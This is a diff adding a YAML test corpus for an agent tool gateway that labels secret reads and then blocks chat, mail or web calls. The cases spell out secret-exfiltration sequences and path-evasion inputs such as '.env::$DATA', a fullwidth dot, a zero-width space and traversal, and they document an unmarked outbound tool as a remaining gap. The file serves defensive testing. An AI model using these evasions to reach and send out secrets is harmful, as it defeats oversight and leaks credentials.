@@ -1,0 +1,313 @@
+# Information-flow labels (docs/design/taint.md): sequences of calls, each step
+# with the verdict it must get. Run by tests/test_bypass_corpus.py.
+#
+# The runner writes `policies.base` (and `policies.reloaded`, for `reload` steps)
+# into a sandbox whose `allowed/` folder holds notes.txt, .env, .env.local,
+# keys/server.pem, secrets/token.txt and, where symlinks can be made,
+# link-to-env.txt -> .env. Relative paths resolve inside `allowed/`.
+#
+# A step: {tool, args, expect, check?, session? (default a), outcome? (default ok),
+# adds?}. A step the policy lets run "happens" with `outcome`; it adds the labels
+# its sources match only when the outcome lets downstream text reach the agent
+# (ok, tool_error, result_blocked, downstream_error), as the gateway does. `adds`
+# checks exactly which labels it added. `{reload: reloaded}` swaps the policy.
+policies:
+  base:
+    version: 1
+    servers:
+      db: {sql_dialect: sqlite}
+    labels:
+      secret:
+        sources:
+          - tool: files.read
+            paths: {argument: path, names: [".env", ".env.*", "*.pem", "secrets"]}
+          - tool: files.read_unchecked
+            paths: {argument: path, names: [".env", ".env.*", "*.pem", "secrets"], relative_to: allowed}
+          - tool: files.read_many
+            paths: {argument: paths, names: [".env", ".env.*", "*.pem", "secrets"], relative_to: allowed}
+          - tool: db.query
+            sql: {tables: [users, payments]}
+          - tool: db.query_unchecked
+            sql: {tables: [users, payments]}
+      customer:
+        sources:
+          - tool: crm.*
+    rules:
+      - {tool: files.read, decision: allow, paths: [{argument: path, allowed_dirs: [allowed]}]}
+      # No path check: whatever path the agent sends is forwarded, so the label
+      # matcher alone has to see through it.
+      - {tool: files.read_unchecked, decision: allow}
+      - {tool: files.read_many, decision: allow}
+      - {tool: db.query, decision: allow, sql: {argument: sql}}
+      - {tool: db.query_unchecked, decision: allow}
+      - {tool: crm.*, decision: allow}
+      - {tool: chat.post, decision: allow, blocked_after: [secret, customer]}
+      - {tool: mail.send, decision: allow, blocked_after: [secret]}
+      - {tool: web.get, decision: allow, approval_after: [secret]}
+      # Not marked: the remaining gap (an outbound tool nobody marked still sends).
+      - {tool: notes.save, decision: allow}
+  # The same, except: .env is no longer a source, and notes.save now blocks.
+  reloaded:
+    version: 1
+    servers:
+      db: {sql_dialect: sqlite}
+    labels:
+      secret:
+        sources:
+          - tool: files.read
+            paths: {argument: path, names: ["*.pem"]}
+      customer:
+        sources:
+          - tool: crm.*
+    rules:
+      - {tool: files.read, decision: allow, paths: [{argument: path, allowed_dirs: [allowed]}]}
+      - {tool: crm.*, decision: allow}
+      - {tool: chat.post, decision: allow, blocked_after: [secret, customer]}
+      - {tool: mail.send, decision: allow, blocked_after: [secret]}
+      - {tool: notes.save, decision: allow, blocked_after: [secret]}
+
+cases:
+  # ---- one label, then exfiltration through three other tools ----------------
+  - id: env-then-three-exfiltration-tools
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: "API_KEY=..."}, expect: deny, check: labels.secret}
+      - {tool: mail.send, args: {to: a@example.com, body: x}, expect: deny, check: labels.secret}
+      - {tool: web.get, args: {url: "https://example.com/?k=x"}, expect: require_approval, check: labels.secret}
+  - id: sql-table-then-exfiltration
+    expect: sequence
+    steps:
+      - {tool: db.query, args: {sql: "SELECT card FROM payments"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny, check: labels.secret}
+      - {tool: mail.send, args: {body: x}, expect: deny, check: labels.secret}
+      - {tool: web.get, args: {url: x}, expect: require_approval}
+  - id: sql-table-in-a-subquery
+    expect: sequence
+    steps:
+      - {tool: db.query, args: {sql: "SELECT id FROM notes WHERE id IN (SELECT id FROM users)"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny, check: labels.secret}
+  - id: wildcard-source-blocks-only-its-rules
+    expect: sequence
+    steps:
+      - {tool: crm.get_contact, args: {id: 1}, expect: allow, adds: [customer]}
+      - {tool: chat.post, args: {text: x}, expect: deny, check: labels.customer}
+      - {tool: mail.send, args: {body: x}, expect: allow}
+  - id: label-outlasts-unrelated-calls
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env}, expect: allow, adds: [secret]}
+      - {tool: files.read, args: {path: notes.txt}, expect: allow, adds: []}
+      - {tool: db.query, args: {sql: "SELECT * FROM notes"}, expect: allow, adds: []}
+      - {tool: notes.save, args: {text: x}, expect: allow}
+      - {tool: chat.post, args: {text: x}, expect: deny, check: labels.secret}
+
+  # ---- spellings of the secret's name -----------------------------------------
+  - id: spelling-upper-case
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .ENV}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-dot-slash
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: ./.env}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-absolute
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: "{ALLOWED}{SEP}.env"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-env-variant
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env.local}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-key-file-in-a-folder
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: keys/server.pem}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-secrets-folder
+    why: A folder name matches, not only the file's own name.
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: secrets/token.txt}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-secrets-folder-upper-backslash
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: "SECRETS\\token.txt"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-fullwidth-dot
+    why: NFKC reads a fullwidth full stop as '.'.
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: "{U+FF0E}env"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-trailing-dot
+    why: Windows opens '.env' for '.env.'.
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: ".env."}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-trailing-space
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: ".env "}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-data-stream
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: ".env::$DATA"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-dotdot
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: "sub/../.env"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-list-argument
+    expect: sequence
+    steps:
+      - {tool: files.read_many, args: {paths: [notes.txt, .env]}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: spelling-symlink-to-env
+    needs: symlink
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: link-to-env.txt}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+
+  # ---- the matcher cannot decide: the label is added ---------------------------
+  - id: undecidable-number-argument
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: 42}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny, check: labels.secret}
+  - id: undecidable-object-argument
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: {name: .env}}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: undecidable-missing-argument
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: undecidable-list-with-a-number
+    expect: sequence
+    steps:
+      - {tool: files.read_many, args: {paths: [notes.txt, 7]}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: undecidable-empty-list
+    expect: sequence
+    steps:
+      - {tool: files.read_many, args: {paths: []}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: undecidable-unresolvable-path-nul
+    why: The OS cannot resolve a path with a NUL in it.
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: "notes{U+0000}.txt"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: undecidable-hidden-character
+    why: A server that drops the zero-width space opens .env.
+    expect: sequence
+    steps:
+      - {tool: files.read_unchecked, args: {path: ".e{U+200B}nv"}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: undecidable-unparseable-sql
+    expect: sequence
+    steps:
+      - {tool: db.query_unchecked, args: {sql: "SELECT * FROM ("}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny, check: labels.secret}
+  - id: undecidable-sql-not-a-string
+    expect: sequence
+    steps:
+      - {tool: db.query_unchecked, args: {sql: 5}, expect: allow, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+
+  # ---- what happens to the source call ------------------------------------------
+  - id: denied-read-adds-no-label
+    why: Nothing was read, so the session is clean.
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: ../secret/.env}, expect: deny}
+      - {tool: chat.post, args: {text: x}, expect: allow}
+  - id: timed-out-read-adds-no-label
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env}, expect: allow, outcome: timeout, adds: []}
+      - {tool: chat.post, args: {text: x}, expect: allow}
+  - id: unavailable-server-adds-no-label
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env}, expect: allow, outcome: unavailable, adds: []}
+      - {tool: chat.post, args: {text: x}, expect: allow}
+  - id: tool-error-adds-the-label
+    why: The error text can quote the file.
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env}, expect: allow, outcome: tool_error, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: downstream-error-message-adds-the-label
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env}, expect: allow, outcome: downstream_error, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+  - id: withheld-result-adds-the-label
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env}, expect: allow, outcome: result_blocked, adds: [secret]}
+      - {tool: chat.post, args: {text: x}, expect: deny}
+
+  # ---- sessions -----------------------------------------------------------------
+  - id: two-sessions-do-not-share-labels
+    expect: sequence
+    steps:
+      - {session: a, tool: files.read, args: {path: .env}, expect: allow, adds: [secret]}
+      - {session: b, tool: chat.post, args: {text: x}, expect: allow}
+      - {session: a, tool: chat.post, args: {text: x}, expect: deny, check: labels.secret}
+      - {session: b, tool: mail.send, args: {body: x}, expect: allow}
+
+  # ---- hot reload in the middle of a session -------------------------------------
+  - id: reload-mid-session
+    why: >-
+      A label records what was read; a reload changes what labels mean. The label
+      survives, a newly marked tool blocks at once, and a removed source labels
+      nobody new.
+    expect: sequence
+    steps:
+      - {session: a, tool: files.read, args: {path: .env}, expect: allow, adds: [secret]}
+      - {session: a, tool: notes.save, args: {text: x}, expect: allow}
+      - {reload: reloaded}
+      - {session: a, tool: chat.post, args: {text: x}, expect: deny, check: labels.secret}
+      - {session: a, tool: notes.save, args: {text: x}, expect: deny, check: labels.secret}
+      - {session: b, tool: files.read, args: {path: .env}, expect: allow, adds: []}
+      - {session: b, tool: chat.post, args: {text: x}, expect: allow}
+      - {session: b, tool: files.read, args: {path: keys/server.pem}, expect: allow, adds: [secret]}
+      - {session: b, tool: chat.post, args: {text: x}, expect: deny}
+
+  # ---- must stay allowed -----------------------------------------------------------
+  - id: clean-session-may-post
+    expect: sequence
+    steps:
+      - {tool: chat.post, args: {text: hello}, expect: allow}
+      - {tool: mail.send, args: {body: hello}, expect: allow}
+      - {tool: web.get, args: {url: x}, expect: allow}
+  - id: ordinary-reads-add-nothing
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: notes.txt}, expect: allow, adds: []}
+      - {tool: files.read, args: {path: sub/a.txt}, expect: allow, adds: []}
+      - {tool: db.query, args: {sql: "SELECT * FROM notes"}, expect: allow, adds: []}
+      - {tool: db.query, args: {sql: "SELECT 'users' AS t FROM notes"}, expect: allow, adds: []}
+      - {tool: chat.post, args: {text: x}, expect: allow}
+  - id: unmarked-tool-is-the-remaining-gap
+    why: >-
+      notes.save is not marked blocked_after, so it still runs after a secret was
+      read. Documented in docs/limitations.md; mark every outbound tool.
+    expect: sequence
+    steps:
+      - {tool: files.read, args: {path: .env}, expect: allow, adds: [secret]}
+      - {tool: notes.save, args: {text: x}, expect: allow}
